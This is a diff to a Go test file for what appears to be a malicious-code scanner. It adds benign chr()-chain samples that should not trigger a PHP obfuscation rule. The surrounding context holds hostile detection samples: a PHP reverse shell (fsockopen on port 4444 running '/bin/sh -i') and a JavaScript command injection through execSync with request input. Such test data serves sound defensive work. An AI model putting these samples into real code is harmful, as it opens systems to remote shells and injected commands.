@@ -52,7 +52,9 @@ func TestBaselineRuleSamples(t *testing.T) {
 		{"php.reverse-shell", "a.php", "<?php $s = fsockopen($h, 4444); exec('/bin/sh -i <&3');", []string{
 			"<?php $s = fsockopen('smtp.example.test', 25);", "<?php exec('/bin/sh -c ls');"}},
 		{"php.chr-chain", "a.php", "<?php $x = " + chrChain + ";", []string{
-			"<?php $x = chr(65) . chr(66) . 'tail';"}},
+			"<?php $x = chr(65) . chr(66) . 'tail';",
+			"<?php $h = chr(137) . chr(80) . chr(78) . chr(71) . chr(13) . chr(10) . chr(26) . chr(10);",
+			"<?php $k .= chr(0) . chr(1) . chr(2) . chr(3) . chr(4) . chr(5) . chr(6) . chr(7);"}},
 
 		{"javascript.child-process-input", "a.js", "execSync(`ls ${req.query.d}`);", []string{
 			"/^a+$/.exec(req.query.d);", "execSync('ls -l');"}},
